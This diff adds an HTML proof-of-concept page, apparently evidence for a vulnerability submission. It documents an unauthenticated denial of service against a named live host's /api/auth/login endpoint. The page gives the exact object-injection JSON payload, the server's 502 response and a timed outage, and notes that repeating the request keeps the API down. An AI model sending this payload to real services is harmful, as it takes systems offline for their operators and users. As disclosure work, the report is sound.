@@ -1,0 +1,29 @@
+<!doctype html><html><head><meta charset="utf-8"><style>
+body{background:#0b1020;color:#d7e0ea;font-family:Consolas,'Courier New',monospace;margin:0;padding:28px}
+h1{color:#7dd3fc;font-size:22px;margin:0 0 4px} h2{color:#f9a8d4;font-size:15px;margin:22px 0 6px;border-bottom:1px solid #21304a;padding-bottom:4px}
+.sub{color:#94a3b8;font-size:13px;margin-bottom:16px}
+pre{background:#050a14;border:1px solid #1e2c44;border-radius:8px;padding:12px;white-space:pre-wrap;word-break:break-word;font-size:12.5px;line-height:1.45;margin:6px 0}
+.cmd{color:#facc15} .out{color:#a7f3d0} .fail{color:#fca5a5;font-weight:bold} .pass{color:#86efac;font-weight:bold}
+.badge{color:#fff;padding:2px 10px;border-radius:6px;font-weight:bold;font-size:12px}
+.ok{color:#0b1020;background:#22c55e;padding:2px 10px;border-radius:6px;font-weight:bold;font-size:12px}
+.meta{color:#64748b;font-size:12px;margin-top:18px}
+.note{color:#fbbf24}
+</style></head><body>
+<h1>PoC #1 - Unauthenticated DoS via object injection di /api/auth/login</h1>
+<div class="sub"><span class="badge" style="background:#dc2626">HIGH</span> <span class="ok">VALIDATED</span> &nbsp; Target: ami.kodegiri.com &nbsp; | &nbsp; 2026-12-12 14:53:52 UTC</div>
+<h2>1. Bukti bahwa satu request anonim menjatuhkan seluruh API</h2><pre><span class="cmd"># GET https://ami.kodegiri.com/api/config (baseline)</span>
+<span class="out">HTTP 200  (214 ms)
+{&quot;appName&quot;:&quot;Agentic Management Intelligence by Kodegiri&quot;,&quot;subAgents&quot;:[{&quot;id&quot;:&quot;agent_prod&quot;,&quot;name&quot;:&quot;Production&quot;,&quot;descriptio</span></pre><pre><span class="cmd"># POST /api/auth/login  body={{&quot;email&quot;:&quot;&quot;,&quot;password&quot;:&quot;&quot;}} (baseline)</span>
+<span class="out">HTTP 400  (308 ms)
+{&quot;error&quot;:&quot;Alamat email &amp; kata sandi wajib diisi&quot;}</span></pre><pre><span class="cmd"># POST /api/auth/login  body={&quot;email&quot;:{&quot;$ne&quot;:null},&quot;password&quot;:&quot;x&quot;}  &lt;-- MALICIOUS</span>
+<span class="fail">HTTP 502  (207 ms)
+Bad Gateway</span></pre><pre><span class="cmd"># Polling setelah payload (setiap 1 detik)</span>
+<span class="fail">t+1s   GET /api/config = 404   |   POST /api/auth/login = 404
+t+2s   GET /api/config = 404   |   POST /api/auth/login = 404
+t+3s   GET /api/config = 404   |   POST /api/auth/login = 404
+t+4s   GET /api/config = 404   |   POST /api/auth/login = 404
+t+5s   GET /api/config = 200   |   POST /api/auth/login = 400
+=&gt; recovered</span></pre><pre class="note">Payload mengirim field "email" sebagai OBJECT JSON (bukan string) -> uncaught error -> proses Node mati.
+Selama mati, SEMUA endpoint /api/* balas 404. Proses restart ~3-4 detik. Bisa diulang -> outage berkelanjutan.</pre>
+<div class="meta">Evidence captured live by automated tester (curl/urllib). Response bodies may be truncated. Report: SUBMISSION_REPORT.md</div>
+</body></html>
